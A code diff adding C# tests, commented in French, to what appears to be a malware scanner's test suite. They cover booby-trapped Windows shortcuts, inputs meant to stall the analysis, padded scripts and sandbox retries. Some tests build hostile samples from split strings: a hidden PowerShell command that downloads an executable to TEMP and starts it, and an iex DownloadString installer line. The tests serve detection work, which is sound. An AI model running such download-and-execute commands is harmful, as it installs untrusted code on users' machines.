@@ -168,6 +168,101 @@ internal static class ScriptEmulatorTests
             "Atelier.lnk", lo);
         truth($"Raccourcis : raccourci ordinaire ({calm.Score})", calm.Verdict == Verdict.Clean, "aucun avis");
 
+        // Fin du raccourci coupée ou abîmée : ce qui a été lu (cible, arguments) suffit toujours à le juger.
+        var cut = engine.ScanBuffer(trapped[..^40], "facture.pdf.lnk", lo);
+        truth($"Raccourcis : raccourci piégé dont la fin manque ({cut.Score})", cut.Verdict == Verdict.Malicious, "jugé sur ce qui reste");
+
+        // Deux programmes dans le même raccourci : celui qui s'affiche et celui qui part.
+        static byte[] TwoTargets(byte[] link, string environment)
+        {
+            byte[] block = new byte[0x314];
+            BitConverter.GetBytes(0x314).CopyTo(block, 0);
+            BitConverter.GetBytes(0xA0000001).CopyTo(block, 4);
+            Encoding.Latin1.GetBytes(environment).CopyTo(block, 8);
+            Encoding.Unicode.GetBytes(environment).CopyTo(block, 8 + 260);
+            return [.. link[..^4], .. block, 0, 0, 0, 0];
+        }
+
+        const string Workshop = @"..\Atelier\atelier.exe", WorkshopPath = @"%ProgramFiles%\Atelier\atelier.exe";
+        var two = engine.ScanBuffer(TwoTargets(Shortcut(ps, lnkArgs.Trim(), WorkshopPath), WorkshopPath), "Atelier.lnk", lo);
+        var same = engine.ScanBuffer(TwoTargets(Shortcut(Workshop, "--profil travail", WorkshopPath), WorkshopPath), "Atelier.lnk", lo);
+        truth($"Raccourcis : un programme affiché, un autre lancé ({two.Score}, ordinaire {same.Score})", two.Verdict == Verdict.Malicious && same.Verdict == Verdict.Clean,
+            "chaque programme désigné est jugé");
+
+        // Raccourcis livrés avec Windows et Visual Studio : le même programme y est écrit deux fois, autrement.
+        static byte[] WithItems(byte[] link, string name)
+        {
+            static byte[] Item(byte[] body) => [(byte)(body.Length + 2), 0, .. body];
+            byte[] date = [0xA7, 0x5C, 0x54, 0x25]; // lue comme du texte, une date donne des lettres chinoises
+            byte[] shortName = Encoding.Latin1.GetBytes(name + (name.Length % 2 == 0 ? "\0\0" : "\0")), wide = Encoding.Unicode.GetBytes(name + "\0");
+            byte[] more = [(byte)(48 + wide.Length), 0, 9, 0, 4, 0, 0xEF, 0xBE, .. date, .. date, 0x2E, 0, .. new byte[28], .. wide, 0x1E, 0];
+            byte[] drive = Item([0x2F, .. "C:\\"u8, .. new byte[19]]), file = Item([0x32, 0, 0, 0xE0, 6, 0, .. date, 0x20, 0, .. shortName, .. more]);
+            byte[] copy = [.. link[..0x4C], (byte)(drive.Length + file.Length + 2), 0, .. drive, .. file, 0, 0, .. link[0x4C..]];
+            copy[0x14] |= 1;
+            return copy;
+        }
+
+        string prompt = @"C:\Windows\System32\" + S("cm", "d.exe");
+        ScanResult[] shipped =
+        [
+            engine.ScanBuffer(WithItems(Shortcut(ps, "", ps + ",0"), S("power", "shell.exe")), "Console.lnk", lo),
+            engine.ScanBuffer(TwoTargets(Shortcut(prompt, "/k \"C:\\Program Files\\Atelier\\outils.bat\"", prompt + ",0"), "%comspec%"), "Outils.lnk", lo)
+        ];
+        var behind = ShortcutReader.Read(WithItems(Shortcut(Workshop, lnkArgs.Trim(), WorkshopPath), S("power", "shell.exe")));
+        truth($"Raccourcis : ceux de Windows et de Visual Studio ({shipped.Sum(s => s.Findings.Count(f => f.RuleId == "LNK.TWOTARGETS"))})",
+            shipped.All(s => s.Findings.All(f => f.RuleId != "LNK.TWOTARGETS")) &&
+            behind is { Target: { } main, OtherTargets: [Workshop] } && main.EndsWith(@"\" + S("power", "shell.exe"), StringComparison.Ordinal),
+            "un même programme écrit deux fois n'est pas une ruse ; un second, différent, est lu en entier");
+
+        // Textes écrits pour faire tourner l'analyse à vide : elle doit rester courte, et trouver quand même.
+        sw.Restart();
+        string hostile = string.Concat(Enumerable.Repeat("<script ", 60_000));
+        engine.ScanBuffer(Encoding.UTF8.GetBytes(hostile), "page.hta", lo);
+        long page = sw.ElapsedMilliseconds;
+        sw.Restart();
+        string command = S("power", "shell -w hid", "den -c \"i", "wr ", url, "a.exe -Out", "File $env:TEMP\\a.exe; st", "art $env:TEMP\\a.exe\"") + "\r\n";
+        string paths = string.Concat(Enumerable.Repeat(@"c:\a ", 60_000)) + "\r\n" + command;
+        var found = engine.ScanBuffer(Encoding.UTF8.GetBytes(paths), "outil.bat", lo);
+        long trap = sw.ElapsedMilliseconds;
+        var alone = engine.ScanBuffer(Encoding.UTF8.GetBytes("echo c:\\a\r\n" + command), "outil.bat", lo);
+        truth($"Textes pièges : analyse courte ({page} ms, puis {trap} ms)", page < 12_000 && trap < 20_000 && alone.Score >= 50 && found.Score >= alone.Score,
+            $"et la commande cachée après le piège est jugée comme si elle était seule ({found.Score} et {alone.Score})");
+
+        // Scripts gonflés : quelques lignes utiles noyées dans des millions de caractères qui ne servent à rien.
+        static string Idle(int length, Func<int, string> line)
+        {
+            var sb = new StringBuilder(length + 100);
+            for (int i = 0; sb.Length < length; i++)
+            {
+                sb.Append(line(i)).Append("\r\n");
+            }
+
+            return sb.ToString();
+        }
+
+        sw.Restart();
+        string notes = Idle(4_500_000, i => $"rem rivage {i} jardin {i * 7}"), unused = Idle(400_000, i => $"set lampe{i}=nuage{i * 3}");
+        int[] padded =
+        [
+            .. new[] { notes + command + notes, unused + command, command + unused }
+                .Select(t => engine.ScanBuffer(Encoding.UTF8.GetBytes("echo c:\\a\r\n" + t), "outil.bat", lo).Score)
+        ];
+        truth($"Scripts gonflés : jugés comme sans leur remplissage ({string.Join(", ", padded)} pour {alone.Score}, {sw.ElapsedMilliseconds} ms)",
+            padded.All(s => s >= alone.Score) && sw.ElapsedMilliseconds < 40_000, "9 millions de caractères de commentaires, ou des variables que rien ne lit");
+
+        string useful = "var jardin = 'rivage';\r\nmontre(jardin);\r\n";
+        string core = ScriptCondenser.Condense(Idle(300_000, i => $"var lampe{i} = 'nuage{i}';") + useful, ".js") ?? "";
+        string real = Idle(300_000, i => $"montre('lampe {i}', {i * 13}, table[{i}]);");
+        truth($"Scripts gonflés : seul le remplissage est retiré ({core.Length} caractères gardés)", core.Contains("jardin = 'rivage'", StringComparison.Ordinal) &&
+            core.Contains("montre(jardin)", StringComparison.Ordinal) && core.Length < 200 && ScriptCondenser.Condense(real, ".js") is null,
+            "une variable lue plus loin est gardée, un vrai gros script n'est pas touché");
+
+        // L'excuse « installe un outil connu avec le script officiel » ne vaut que pour un texte lu jusqu'au bout.
+        string official = S("i", "ex ((New-Object Net.Web", "Client).Download", "String('https://community.chocolatey.org/install.ps1'))") + "\r\n";
+        string far = Idle(420_000, i => $"# rivage {i} jardin {i * 7}");
+        truth("Installation officielle : excusée seule, jamais devant un long remplissage", ScriptTells.OnlyOfficialInstall(official) && !ScriptTells.OnlyOfficialInstall(official + far),
+            "une commande cachée plus loin n'en profite pas");
+
         // Cible rangée sur un autre ordinateur (bloc réseau du format) : serveur d'Internet ou partage de l'entreprise.
         static byte[] Remote(string share, string rest)
         {
@@ -213,6 +308,27 @@ internal static class ScriptEmulatorTests
             truth($"Bac à sable : programme isolé ({first} ms, puis {sw.ElapsedMilliseconds} ms)",
                   isolated is { } iso && iso.Commands.Any(c => c.Contains("rempart-test", StringComparison.Ordinal)) && ReferenceEquals(isolated, again),
                   "exécuté hors du service, une seule fois par contenu");
+
+            // PC surchargé : un script lu trop vite n'est jamais classé « sain » pour de bon, il est relu quand le PC respire.
+            var runner = ScriptEmulator.IsolatedRunner;
+            string busy = Path.Combine(Path.GetTempPath(), $"rempart-{Guid.NewGuid():N}.js");
+            try
+            {
+                File.WriteAllText(busy, "var jardin = \"rivage " + Guid.NewGuid().ToString("N") + "\"; WScript.Echo(jardin);");
+                ScriptEmulator.IsolatedRunner = (_, _) => new EmulationReport { TimedOut = true, Hurried = true };
+                var rushed = engine.ScanFile(busy, new ScanOptions());
+                ScriptEmulator.IsolatedRunner = (_, _) => null;
+                var absent = engine.ScanFile(busy, new ScanOptions());
+                ScriptEmulator.IsolatedRunner = runner;
+                var later = engine.ScanFile(busy, new ScanOptions());
+                truth("Bac à sable : script relu quand le PC était surchargé", rushed.Incomplete && absent.Incomplete && later is { Incomplete: false, Verdict: Verdict.Clean } &&
+                    ReferenceEquals(later, engine.ScanFile(busy, new ScanOptions())), "un résultat incomplet n'est jamais gardé, un résultat complet l'est");
+            }
+            finally
+            {
+                ScriptEmulator.IsolatedRunner = runner;
+                File.Delete(busy);
+            }
 
             // Chaîne complète : fichier analysé → bac à sable → cerveau → verdict.
             var o = new ScanOptions { MaliciousThreshold = options.MaliciousThreshold, SuspiciousThreshold = options.SuspiciousThreshold, UseCache = false };
